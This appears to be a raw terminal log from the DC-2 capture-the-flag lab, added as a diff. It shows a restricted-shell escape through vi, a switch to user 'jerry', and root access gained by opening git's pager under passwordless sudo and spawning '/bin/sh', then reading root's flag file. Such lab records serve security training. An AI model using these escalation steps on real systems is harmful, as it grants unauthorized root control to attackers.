@@ -1,0 +1,162 @@
+
+----- login -----
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sun Nov 29 23:48:46 2026 from 10.0.2.3
+tom@DC-2:~$ vi
+[?1h=[1;50r[m[m[0m[H[J[2;1H[1m~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~[0m[17;92HVIM - Vi IMproved[19;93Hversion 7.4.576[20;89Hby Bram Moolenaar et al.[21;73HModified by pkg-vim-maintainers@lists.alioth.debian.org[22;79HVim is open source and freely distributable[24;89HSponsor Vim development![25;78Htype  :help sponsor[1m<Enter>[0m    for information[27;78Htype  :q[1m<Enter>[0m[15Cto exit[28;78Htype  :help[1m<Enter>[0m  or  [1m<F1>[0m  for on-line help[29;78Htype  :help version7[1m<Enter>[0m   for version info[31;86HRunning in Vi compatible mode[32;78Htype  :set nocp[1m<Enter>[0m[8Cfor Vim defaults[33;78Htype  :help cp-default[1m<Enter>[0m for info on this[1;1H[50;1H:set shell=/bin/bash[1;1H[50;1H[K[50;1H:shell[?1l>[50;1H
+tom@DC-2:~$ export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+tom@DC-2:~$ su jerry
+Password: 
+----- jerry shell -----
+
+jerry@DC-2:/home/tom$ 
+----- sudo -l -----
+sudo -l
+Matching Defaults entries for jerry on DC-2:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User jerry may run the following commands on DC-2:
+    (root) NOPASSWD: /usr/bin/git
+jerry@DC-2:/home/tom$ 
+----- git help pager -----
+sudo /usr/bin/git -p help config
+[?1h=GIT-CONFIG(1)                                                                                Git Manual                                                                               GIT-CONFIG(1)[m
+[m
+[m
+[m
+NAME[m
+       git-config - Get and set repository or global options[m
+[m
+SYNOPSIS[m
+       git config [<file-option>] [type] [-z|--null] name [value [value_regex]][m
+       git config [<file-option>] [type] --add name value[m
+       git config [<file-option>] [type] --replace-all name value [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get name [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-all name [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-regexp name_regex [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-urlmatch name URL[m
+       git config [<file-option>] --unset name [value_regex][m
+       git config [<file-option>] --unset-all name [value_regex][m
+       git config [<file-option>] --rename-section old_name new_name[m
+       git config [<file-option>] --remove-section name[m
+       git config [<file-option>] [-z|--null] -l | --list[m
+       git config [<file-option>] --get-color name [default][m
+       git config [<file-option>] --get-colorbool name [stdout-is-tty][m
+       git config [<file-option>] -e | --edit[m
+[m
+[m
+DESCRIPTION[m
+       You can query/set/replace/unset options with this command. The name is actually the section and the key separated by a dot, and the value will be escaped.[m
+[m
+       Multiple lines can be added to an option by using the --add option. If you want to update or unset an option which can occur on multiple lines, a POSIX regexp value_regex needs to be[m
+       given. Only the existing values that match the regexp are updated or unset. If you want to handle the lines that do not match the regex, just prepend a single exclamation mark in front[m
+       (see also the section called “EXAMPLES”).[m
+[m
+       The type specifier can be either --int or --bool, to make git config ensure that the variable(s) are of the given type and convert the value to the canonical form (simple decimal number[m
+       for int, a "true" or "false" string for bool), or --path, which does some path expansion (see --path below). If no type specifier is passed, no checks or transformations are performed on[m
+       the value.[m
+[m
+       When reading, the values are read from the system, global and repository local configuration files by default, and options --system, --global, --local and --file <filename> can be used to[m
+       tell the command to read from only that location (see the section called “FILES”).[m
+[m
+       When writing, the new value is written to the repository local configuration file by default, and options --system, --global, --file <filename> can be used to tell the command to write to[m
+       that location (you can say --local but that is the default).[m
+[m
+       This command will fail with non-zero status upon error. Some exit codes are:[m
+[m
+        1. The config file is invalid (ret=3),[m
+[m
+        2. can not write to the config file (ret=4),[m
+[m
+        3. no section or name was provided (ret=2),[m
+:[K
+----- shell from pager -----
+[K![K//[Kbb[Kii[Knn[K//[Kss[Khh[K[K!/bin/sh
+[?1l># 
+----- root identity -----
+id; hostname; whoami
+uid=0(root) gid=0(root) groups=0(root)
+DC-2
+root
+# 
+----- root flag read -----
+ls -la /root; echo ---; cat /root/final-flag.txt
+total 32
+drwx------  2 root root 4096 Mar 21  2019 .
+drwxr-xr-x 21 root root 4096 Mar 10  2019 ..
+-rw-------  1 root root  207 Mar 21  2019 .bash_history
+-rw-r--r--  1 root root  570 Jan 31  2010 .bashrc
+-rw-r--r--  1 root root  427 Mar 21  2019 final-flag.txt
+-rw-------  1 root root   46 Mar 21  2019 .lesshst
+-rw-------  1 root root  232 Mar 21  2019 .mysql_history
+-rw-r--r--  1 root root  140 Nov 19  2007 .profile
+---
+ __    __     _ _       _                    _ 
+/ / /\ \ \___| | |   __| | ___  _ __   ___  / \
+\ \/  \/ / _ \ | |  / _` |/ _ \| '_ \ / _ \/  /
+ \  /\  /  __/ | | | (_| | (_) | | | |  __/\_/ 
+  \/  \/ \___|_|_|  \__,_|\___/|_| |_|\___\/   
+
+
+Congratulatons!!!
+
+A special thanks to all those who sent me tweets
+and provided me with feedback - it's all greatly
+appreciated.
+
+If you enjoyed this CTF, send me a tweet via @DCAU7.
+
+# 
